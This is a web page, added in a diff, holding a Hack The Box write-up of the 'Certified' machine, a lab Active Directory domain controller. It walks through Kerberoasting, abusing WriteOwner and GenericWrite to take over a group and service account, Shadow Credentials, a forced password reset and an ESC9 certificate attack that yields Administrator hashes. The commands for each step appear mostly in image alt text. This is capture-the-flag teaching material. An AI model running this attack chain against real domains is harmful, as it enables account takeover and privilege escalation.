@@ -1,0 +1,199 @@
+<!doctype html>
+<html lang="en">
+<head><base href="../">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Certified - n30xsec</title>
+<link rel="icon" type="image/svg+xml" href="assets/icons/n30xsec.svg?v=2">
+<meta name="robots" content="noindex">
+<meta name="description" content="Certified, a medium Hack The Box machine: WriteOwner escalations, Shadow Credentials, and an ESC9 certificate attack up to Administrator.">
+<script src="js/theme.js"></script>
+<link rel="stylesheet" href="css/journal.css">
+<script type="module" src="js/journal.js"></script>
+</head>
+<body data-page="writeup">
+  <article class="report" lang="en" data-original-language="en">
+    <a class="back" href="writeups/">Writeups</a>
+    
+    <div class="writeup-header">
+          <div class="writeup-title-container">
+            <div>
+              <h1 class="writeup-title">Certified</h1>
+
+              <div class="writeup-meta">
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <rect
+                      x="3"
+                      y="4"
+                      width="18"
+                      height="18"
+                      rx="2"
+                      ry="2"
+                    ></rect>
+                    <line x1="16" y1="2" x2="16" y2="6"></line>
+                    <line x1="8" y1="2" x2="8" y2="6"></line>
+                    <line x1="3" y1="10" x2="21" y2="10"></line>
+                  </svg>
+                  <time datetime="2025-08-03">August 3, 2025</time>
+                </div>
+
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <circle cx="12" cy="12" r="10"></circle>
+                    <polyline points="12 6 12 12 16 14"></polyline>
+                  </svg>
+                  <span>20 min read</span>
+                </div>
+
+                <div class="meta-item">
+                  <span class="difficulty medium">Medium</span>
+                </div>
+
+                <div class="meta-item">
+                  <img src="assets/icons/htb-icon.svg" alt="Hack The Box" />
+                  <span>Hack The Box</span>
+                </div>
+              </div>
+
+              <div class="writeup-tags">
+                <span class="writeup-tag">Windows</span>
+                <span class="writeup-tag">Active Directory</span>
+                <span class="writeup-tag">Kerberoasting</span>
+                <span class="writeup-tag">Shadow Credentials</span>
+                <span class="writeup-tag">ADCS</span>
+                <span class="writeup-tag">ESC9</span>
+                <span class="writeup-tag">BloodHound</span>
+              </div>
+            </div>
+
+            <img src="assets/images/writeups/certified/certified.png" alt="Certified" class="machine-logo" />
+          </div>
+        </div>
+
+        <!-- Contenido del Write-up -->
+        <div class="writeup-content">
+<h2 id="recon">Reconnaissance</h2>
+<p>Certified is a domain controller with AD CS exposed. We start with a valid account: <code>judith.mader</code> / <code>judith09</code>.</p>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/01.png" alt=") nmap -p53,88,135,139,389,445,464,593,636,3268,3269,5985,9389 -sCV -oN targetted 10.10.11" width="1334" height="640" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/02.png" alt="Microsoft Windows Active Directory LDAP (Domain: certified.htb0., Site: Default-First-Site" width="1315" height="255" loading="lazy" decoding="async"></figure>
+<p>With credentials in hand, the first pass is always shares and WinRM:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/03.png" alt=") smbmap -H 10.10.11.41 -u judith.mader -p judith@9" width="1121" height="281" loading="lazy" decoding="async"></figure>
+<p>WinRM is closed to judith, so we keep enumerating the domain:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/04.png" alt="WINRM 10.10.11.41 5985 DCO1 *1 Windows 10 / Server 2019 Build 17763 (name:DC@1) (domain:" width="1328" height="144" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/05.png" alt="* Windows 10 / Server 2019 Build 17763 x64 (name:DCO1) (domain:certified.htb) (signing:T" width="1723" height="366" loading="lazy" decoding="async"></figure>
+
+<h2 id="roast">Kerberoasting and clock skew</h2>
+<p>We look for accounts with SPNs. <code>management_svc</code> stands out:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/06.png" alt="/usr/local/lib/python2.7/site-packages/OpenSSL/crypto.py:14: CryptographyDeprecationWarnin" width="1916" height="382" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/07.png" alt="/usr/local/lib/python2.7/site-packages/OpenSSL/crypto.py:14: CryptographyDeprecationWarnin" width="1904" height="379" loading="lazy" decoding="async"></figure>
+<p>The ticket request fails at first, and the reason is not permissions: our clock is out of sync with the DC. Kerberos will not accept a skewed timestamp:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/08.png" alt="sudo apt update &amp;&amp; sudo apt install ntpdate" width="493" height="45" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/09.png" alt="2025-08-03 04:52:07.130287 (-0400) -61225.648576 +/- 0.063061 10.10.11.41 s1 no-leap" width="952" height="175" loading="lazy" decoding="async"></figure>
+<p>After syncing, the TGS comes back:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/10.png" alt="/usr/local/lib/python2.7/site-packages/OpenSSL/crypto.py:14: CryptographyDeprecationWarnin" width="1879" height="604" loading="lazy" decoding="async"></figure>
+<p>We try to crack it against rockyou, but this password is not in the list:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/11.png" alt="OpenCL API (OpenCL 3.0 PoCL 3.1+debian Linux, None+Asserts, RELOC, SPIR, LLVM 15.0.6, SLEE" width="1525" height="462" loading="lazy" decoding="async"></figure>
+<p>AS-REP Roasting is also a dead end, since no account has pre-authentication disabled:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/12.png" alt="-1 Kerberos SessionError: KDC_ERR_CLIENT_REVOKED(Clients credentials have been revoked)" width="1020" height="349" loading="lazy" decoding="async"></figure>
+<p>The Windows build is worth noting, because AD CS being published on 9389 hints at certificate-based paths later:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/13.png" alt="SMB 10.10.11.41 445 DCO1 *1 Windows 10 / Server 2019 Build 17763 x64 (name:DC01) (domain" width="1654" height="141" loading="lazy" decoding="async"></figure>
+
+<h2 id="bloodhound">The WriteOwner path</h2>
+<p>BloodHound makes the intended route obvious. First, <code>management_svc</code> can log in remotely (<code>CanPSRemote</code>):</p>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/14.png" alt="bloodhound-python -c all -u judith.mader -p judith09 -ns 10.10.11.41 -d certified.htb" width="922" height="438" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/15.png" alt="ERTIFIED.HTB" width="978" height="179" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/16.png" alt="Capture 16" width="394" height="262" loading="lazy" decoding="async"></figure>
+<p>More importantly, judith has <strong>WriteOwner</strong> over the <code>MANAGEMENT</code> group:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/17.png" alt="MANAGEMENT@CERTIFIED.HTE" width="261" height="323" loading="lazy" decoding="async"></figure>
+<p>And that group has <strong>GenericWrite</strong> over <code>management_svc</code>. So the plan writes itself: become owner of the group, add ourselves, and then abuse GenericWrite on the service account.</p>
+<p>We confirm with ldapdomaindump that <code>management_svc</code> is in <em>Remote Management Users</em>, which is why it can use WinRM:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/18.png" alt="ldapdomaindump -u &#x27;certified.htb\judith.mader&#x27; -p judith@9 10.10.11.41" width="928" height="212" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/19.png" alt="domain_computers.grep &amp; domain_computers_by os.html domain_groups.json domain_policy" width="1598" height="151" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/20.png" alt="‘management" width="1832" height="85" loading="lazy" decoding="async"></figure>
+
+<h2 id="takeover">Taking over the group and the account</h2>
+<p>We change the group owner:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/21.png" alt=") owneredit.py -action write -new-owner judith.mader -target management certified.htb/judi" width="1132" height="238" loading="lazy" decoding="async"></figure>
+<p>Then we grant ourselves the right to modify its membership:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/22.png" alt="» dacledit.py -action &#x27;write&#x27; -rights &#x27;WriteMembers&#x27; -principal &#x27;judith.mader&#x27; -target-dn" width="1769" height="178" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/23.png" alt="ssingusn  ON-UANAGEMENTCN-USERS DC-CERTIFED DG-HTR" width="504" height="110" loading="lazy" decoding="async"></figure>
+<p>And we add judith to the group:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/24.png" alt="net rpc group addmem management judith.mader -U certified.htb/judith.mader%sjudith" width="1228" height="120" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/25.png" alt="net rpc group members management -U certified.htb/judith.mader%judith09 -S 10.10.11." width="974" height="141" loading="lazy" decoding="async"></figure>
+<p>After verifying the membership, we use Shadow Credentials against <code>management_svc</code>, since GenericWrite is enough to write <code>msDS-KeyCredentialLink</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/26.png" alt="For other optional parameters, view the pyWhisker documentation." width="606" height="191" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/27.png" alt="net rpc group members management -U certified.htb/judith.mader%judith09 -S 10.10.11." width="1033" height="157" loading="lazy" decoding="async"></figure>
+<p>pywhisker adds the credential and exports a PEM certificate and key:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/28.png" alt="python3 pywhisker.py -d certified.htb” -u &#x27;judith.mader&#x27; -p &#x27;judith09&#x27; --target &#x27;manage" width="1513" height="349" loading="lazy" decoding="async"></figure>
+<p>With PKINIT we request a TGT for the account:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/29.png" alt="../gettgtpkinit.py -cert-pem test2 cert.pem -key-pem test2 priv.pem certified.htb/manageme" width="1484" height="579" loading="lazy" decoding="async"></figure>
+<p>certipy's shadow flow hits a couple of errors that have nothing to do with permissions - it needs the right target and DC IP flags:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/30.png" alt=") certipy shadow auto -dc-ip 10.10.11.41 -u judith.mader@certified.htb -account &#x27;managemen" width="1424" height="446" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/31.png" alt="File /home/lordvortex/Exploits/env/1ib/python3.11/site-packages/certipy_ad-4.8.2-py3.11.e" width="1669" height="222" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/32.png" alt=") certipy shadow auto -dc-ip 10.10.11.41 -u judith.mader@certified.htb -account &#x27;managemen" width="1466" height="473" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/33.png" alt=") certipy shadow auto -dc-ip 10.10.11.41 -u judith.mader@certified.htb -account &#x27;managemen" width="1410" height="463" loading="lazy" decoding="async"></figure>
+<p>Once the flags are right, we recover the NTLM hash and validate it:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/34.png" alt="SMB 10.10.11.41 445 DCO1 * Windows 10 / Server 2019 Build 17763 x64 (name:DC01) (domain:" width="1653" height="124" loading="lazy" decoding="async"></figure>
+<p>And we log in with WinRM:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/35.png" alt="Warning: Remote path completions is disabled due to ruby limitation: quoting_detection_pro" width="1458" height="311" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/36.png" alt="python3 ../../gettgtpkinit.py -cert-pem test2 cert.pem -key-pem test2 priv.pem -dc-ip 10" width="1573" height="330" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/37.png" alt="; python3 ../../getn asﬁ?éy -key 374a80e639dddaca5f2c0c9a906b73d409090c488ef1f911f64237c41" width="1410" height="340" loading="lazy" decoding="async"></figure>
+<p>We are in as <code>management_svc</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/38.png" alt="BUILTIN\Remote Management Users Alias S-1-5-32-580 Mandatory group, Enabled by default, En" width="1698" height="441" loading="lazy" decoding="async"></figure>
+
+<h2 id="ca_operator">The certificate operator</h2>
+<p>Certify finds no obviously vulnerable template for this user yet:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/39.png" alt="* Using current user&#x27;s unrolled group SIDs for vulnerability checks." width="1350" height="893" loading="lazy" decoding="async"></figure>
+<p>We run SharpHound from the box and bring the results back:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/40.png" alt="*Evil-WinRM* PS C:\Temp ./SharpHound.exe All" width="1865" height="240" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/41.png" alt="Info: Downloading C:\Temp\20250803042225_BloodHound.zip to 20250803042225_BloodHound.zip" width="956" height="236" loading="lazy" decoding="async"></figure>
+<p>BloodHound shows we have <strong>GenericAll</strong> over <code>ca_operator</code>, the certificate operator. That is a free password reset.</p>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/42.png" alt="PERATOR@CERTIFIED.HTB" width="831" height="548" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/43.png" alt="*Evil-WinRM* PS C:\Temp Set-DomainObject -Identity ca_operator -SET @serviceprincipalnam" width="1281" height="139" loading="lazy" decoding="async"></figure>
+<p>Kerberoasting ca_operator and cracking it does not work:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/44.png" alt="*Evil-WinRM* PS C:\Temp Get-DomainUser -Identity ca_operator  Select-Object -ExpandPrope" width="1187" height="132" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/45.png" alt="*Evil-WinRM* PS C:\Temp .\Rubeus.exe kerberoast /user:ca_operator /nowrap" width="1912" height="758" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/46.png" alt="Impacket v0.13.0.dev0+20250801.113918.849c74b7 - Copyright Fortra, LLC and its affiliated" width="1778" height="332" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/47.png" alt="Impacket v0.13.0.dev0+20250801.113918.849c74b7 - Copyright Fortra, LLC and its affiliated" width="1911" height="597" loading="lazy" decoding="async"></figure>
+<p>So we simply reset the password with PowerView:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/48.png" alt="*Evil-WinRM* PS C:\Temp Set-DomainUserPassword -Identity ca_operator -AccountPassword $Us" width="1156" height="158" loading="lazy" decoding="async"></figure>
+<p>It works, but ca_operator cannot use WinRM:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/49.png" alt="SMB 10.10.11.41 445 DCO1 * Windows 10 / Server 2019 Build 17763 x64 (name:DC01) (domain:" width="1649" height="166" loading="lazy" decoding="async"></figure>
+<p>We try Invoke-Command and RunasCS, and both are denied:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/50.png" alt="Connecting to remote server localhost failed with the following error message : Access is" width="1735" height="178" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/51.png" alt="operator ca," width="1919" height="114" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/52.png" alt="*Evil-WinRM* PS C:\Temp .\RunasCs.exe ca_operator &#x27;Password123!&#x27; cmd.exe /c ping -c 1 10" width="1494" height="162" loading="lazy" decoding="async"></figure>
+<p>The reason is clear once we look at the template permissions: ca_operator is not in the certificate administrators group, so it has no special rights on the machine - only enrollment rights.</p>
+
+<h2 id="esc9">ESC9</h2>
+<p>From Linux, certipy enumerates the templates with ca_operator's credentials. Filtering for vulnerabilities turns up a template affected by <strong>ESC9</strong>: it has no security extension, which means the SID is not embedded in the certificate:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/53.png" alt="» certipy find -u ca_operator -p &#x27;Password123!&#x27; -dc-ip 10.10.11.41 -stdout  certificates" width="987" height="100" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/54.png" alt=") cat certificates  grep &#x27;Vulnerabilities&#x27; -B 62 -A 2" width="1076" height="877" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/55.png" alt="Write Owner Principals : CERTIFIED.HTB\Domain Admins" width="1282" height="278" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/56.png" alt="o 3Je (No Security Extension on Template): A certificate template is configured not to i" width="1119" height="89" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/57.png" alt="5ZOID_NTDS_CA_SECURITY_EXT (OID 1.3.6.1.4.1.311.25.2 ) security extension in the certifica" width="1123" height="462" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/58.png" alt="Controllers (under HKLM\SYSTEM\CurrentControlSet\Services\Kdc ) is setto 1 (Compatibility" width="1131" height="373" loading="lazy" decoding="async"></figure>
+<p>Two conditions have to hold. First, the KDC must accept certificates without the strong mapping check; the registry value under <code>Kdc</code> needs to be 0:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/59.png" alt="*Evil-WinRM* PS C:\Temp reg query HKLM\SYSTEM\CurrentControlSet\Services\Kdc" width="825" height="414" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/60.png" alt="Client Authentication" width="487" height="52" loading="lazy" decoding="async"></figure>
+<p>Second, the template must allow client authentication, and we must have enrollment rights. Both are true:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/61.png" alt="Enrollment Rights : CERTIFIED.HTB\operator ca" width="750" height="124" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/62.png" alt="i. With UPN Manipulation (in Compatibility Mode or Disabled Mode): If an attacker has cont" width="1144" height="451" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/63.png" alt="In Windows Active Directory, a User Principal Name (UPN) is the name of a system user in a" width="1227" height="226" loading="lazy" decoding="async"></figure>
+<p>ESC9 works like this: because the certificate carries our UPN but no SID, we can change our own UPN to the victim's, request a certificate, then revert the UPN. The certificate is issued for that UPN, and when we authenticate with it the KDC trusts what it says.</p>
+<p>We set ca_operator's UPN to <code>administrator</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/64.png" alt=") certipy account -u &#x27;management_svc@certified.htb&#x27; -hashes :a091c1832bcdd4677c28b5a6a1295" width="1713" height="186" loading="lazy" decoding="async"></figure>
+<p>Request the certificate:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/65.png" alt="certipy req -u ca_operator@certified.htb -p &#x27;Password123!&#x27; -dc-ip 10.10.11.41 -target &#x27;C" width="1702" height="250" loading="lazy" decoding="async"></figure>
+<p>Revert the UPN so nothing looks odd:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/66.png" alt=") certipy account -u &#x27;management_svc@certified.htb&#x27; -hashes :a091c1832bcdd4677c28b5a6a1295" width="1827" height="239" loading="lazy" decoding="async"></figure>
+<p>And authenticate with the PFX. Certipy returns Administrator's hashes:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/67.png" alt=") certipy auth -dc-ip &#x27;10.10.11.41&#x27; -pfx &#x27;administrator.pfx&#x27; -username &#x27;administrator&#x27; -do" width="1241" height="440" loading="lazy" decoding="async"></figure>
+<p>With that hash we log in as Administrator:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/certified/68.png" alt="Warning: Remote path completions is disabled due to ruby limitation: quoting_detection_pro" width="1508" height="320" loading="lazy" decoding="async"></figure>
+
+        </div>
+  </article>
+</body>
+</html>
